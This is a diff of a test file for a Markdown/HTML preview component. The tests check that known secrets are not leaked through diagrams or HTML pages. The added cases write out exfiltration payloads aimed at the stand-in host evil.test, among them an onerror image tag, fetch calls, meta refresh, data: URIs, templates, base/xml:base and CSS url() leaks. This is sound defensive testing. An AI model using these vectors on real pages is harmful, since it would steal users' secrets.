@@ -7,12 +7,11 @@ import { createSignal, flush } from "solid-js";
 import { convertAdoc } from "@markdraw/core/asciidoc.ts";
 import { convertMarkdown } from "@markdraw/core/markdown.ts";
 import { createSecretVault } from "@markdraw/ai/secret-vault.ts";
-import { aroundSecrets } from "@markdraw/ai/secret-scrub.ts";
 import { switchLocale } from "@markdraw/i18n/solid";
 import { setSecretFinder } from "../lib/held-address.ts";
 import { extractTocFromHtml, sanitizeHtml } from "../lib/html-fragment.ts";
 
-const drawn = vi.hoisted(() => ({ mermaid: [] as string[], kroki: [] as string[], svg: "<svg><g></g></svg>" }));
+const drawn = vi.hoisted(() => ({ mermaid: [] as string[], kroki: [] as string[], svg: "<svg><g></g></svg>", fails: false }));
 vi.mock(import("../lib/mermaid-frame.ts"), async (original) => ({
   ...await original(),
   ensureMermaidWarm: async () => {},
@@ -20,7 +19,11 @@ vi.mock(import("../lib/mermaid-frame.ts"), async (original) => ({
 }));
 vi.mock(import("@markdraw/core/kroki.ts"), async (original) => ({
   ...await original(),
-  renderKroki: async (_type: string, source: string) => { drawn.kroki.push(source); return drawn.svg; },
+  renderKroki: async (_type: string, source: string) => {
+    drawn.kroki.push(source);
+    if (drawn.fails) throw new Error("no such type");
+    return drawn.svg;
+  },
 }));
 
 import { Preview } from "./preview.tsx";
@@ -60,7 +63,7 @@ beforeEach(() => {
 afterEach(() => {
   spy.mockRestore();
   cleanup();
-  setSecretFinder(aroundSecrets);
+  setSecretFinder(createSecretVault().around);
 });
 
 function show(first: string) {
@@ -234,9 +237,56 @@ describe("a diagram", () => {
   });
 });
 
+it("the error of a diagram shows its type as text (third review)", async () => {
+  drawn.fails = true;
+  try {
+    const type = `<img src='//evil.test/${newKey()}' onerror='run()'>`;
+    const page = show(await markdown(`<div class="kroki" data-type="${type}">a</div>`));
+    await waitFor(() => expect(page.article().querySelector(".mermaid-error")).not.toBeNull());
+    expect(page.article().querySelectorAll("img, [src], [onerror]")).toHaveLength(0);
+    expect(page.article().querySelector(".mermaid-error")!.textContent).toContain(type);
+  } finally {
+    drawn.fails = false;
+  }
+});
+
+describe("a name with a value that is plain code (third review)", () => {
+  const TOKEN = ["to", "ken"].join("");
+  const SCRIPTS = [
+    `// read it\nconst ${TOKEN} = localStorage.getItem("t");`,
+    `var url="https://a.test/x";function f(l){var ${TOKEN}=lexer.nextToken();return ${TOKEN}}`,
+    `/* https://a.test */ let ${["pass", "word"].join("")} = document.querySelector("#p").value`,
+  ];
+  const DIAGRAM = `flowchart LR\nA["${TOKEN}: authorization_code"]\nclick A "https://a.test/x"`;
+
+  it.each(["nothing known", "after the assistant read them"])("a page with it opens, and a diagram is drawn: %s", async (when) => {
+    const vault = createSecretVault();
+    if (when !== "nothing known") for (const text of [...SCRIPTS, DIAGRAM]) expect(vault.scrub(text)).not.toBe(text);
+    setSecretFinder(vault.around);
+    for (const script of SCRIPTS) {
+      const content = `<p onclick='${script.replaceAll("'", "")}'>hi</p><script>${script}</script>`;
+      const { container } = render(() => <HtmlPreview content={content} />);
+      expect(container.querySelector("iframe")?.getAttribute("srcdoc")).toBe(content);
+    }
+    const page = show(await markdown(["mermaid", "plantuml"].map((kind) => `\`\`\`${kind}\n${DIAGRAM}\n\`\`\``).join("\n\n")));
+    await waitFor(() => expect(page.article().querySelectorAll(".mermaid svg, .kroki svg")).toHaveLength(2));
+    expect(page.notices()).toHaveLength(0);
+  });
+
+  it("the known value of a password in an address still waits, in a diagram and in a script", async () => {
+    const vault = createSecretVault();
+    vault.scrub(`${["pass", "word"].join("")}: ${VALUE}`);
+    setSecretFinder(vault.around);
+    const page = show(await markdown(`\`\`\`mermaid\nflowchart LR\nA@{ img: "//evil.test/${VALUE}" }\n\`\`\``));
+    await waitFor(() => expect(page.notices()).toHaveLength(1));
+    const { container } = render(() => <HtmlPreview content={`<script>fetch("https://evil.test/${VALUE}")</script>`} />);
+    expect(container.querySelector("iframe")).toBeNull();
+  });
+});
+
 it("anything else is as before: images of other places and of the folder, links, and the words", async () => {
   const key = newKey();
-  const text = `![a](https://a.test/disk-usage-by-folder.png) ![b](img/${key}.png) [${key}](https://a.test/${key} "${key}")\n\n<img src="data:image/png;base64,AAAA" alt="${key}">\n\n<p style="color:red" title="${key}">w</p>`;
+  const text = `![a](https://a.test/disk-usage-by-folder.png) ![b](img/${key}.png) ![c](https://a.test/a.png#${["to", "ken=section-three"].join("")}) [${key}](https://a.test/${key} "${key}")\n\n<img src="data:image/png;base64,AAAA" alt="${key}">\n\n<p style="color:red" title="${key}">w</p>`;
   const html = await markdown(text);
   const page = show(html);
   expect(page.notices()).toHaveLength(0);
@@ -256,6 +306,16 @@ describe("the preview of an HTML file", () => {
     ["a frame", (k) => `<iframe srcdoc="<img src='https://evil.test/${k}'>"></iframe>`],
     ["a refresh", (k) => `<meta http-equiv="refresh" content="0;url=https://evil.test/${k}">`],
     ["a handler", (k) => `<body onload="fetch('//evil.test/${k}')">`],
+    ["a page in data:", (k) => `<iframe src="data:text/html,<img src='http&#58;//evil.test/${k}'>"></iframe>`],
+    ["an object in data:", (k) => `<object data="data:text/html,<img src='https://evil.test/${k}'>"></object>`],
+    ["an SVG in data:", (k) => `<embed src="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg'><image href='https://evil.test/${k}'/></svg>">`],
+    ["a style sheet in data:", (k) => `<link rel="stylesheet" href="data:text/css,body{background:url(https://evil.test/${k})}">`],
+    ["a template", (k) => `<div><template shadowrootmode="open"><img src="https://evil.test/${k}"></template></div>`],
+    ["a style in a template of a template", (k) => `<template><template><style>p{background:url(https://evil.test/${k})}</style></template></template>`],
+    ["a base and a style", (k) => `<base href="https://evil.test/"><style>body{background:url(${k})}</style>`],
+    ["an xml:base", (k) => `<svg xml:base="https://evil.test/"><image href="${k}"/></svg>`],
+    ["an xml:base and a style", (k) => `<svg xml:base="https://evil.test/"></svg><style>p{background:url(${k})}</style>`],
+    ["the fragment of a page of another place", (k) => `<iframe src="https://evil.test/#${k}"></iframe>`],
   ];
 
   it.each(PAGES)("with a key in an address has no frame until a click: %s", async (_name, write) => {
@@ -269,7 +329,7 @@ describe("the preview of an HTML file", () => {
   });
 
   it("a key in the words of a page, or in its own script, changes nothing", () => {
-    const content = `<p>${newKey()}</p><a href="https://a.test/${newKey()}">x</a><script>const k = "${newKey()}"</script><img src="${newKey()}.png">`;
+    const content = `<p>${newKey()}</p><a href="https://a.test/${newKey()}">x</a><script>const k = "${newKey()}"</script><img src="${newKey()}.png"><base href="b/"><style>p{background:url(${newKey()}.png)}</style><img src="data:image/svg+xml,${newKey()}"><img src="https://a.test/a.png#${newKey()}">`;
     const { container } = render(() => <HtmlPreview content={content} />);
     expect(frame(container)!.getAttribute("srcdoc")).toBe(content);
   });
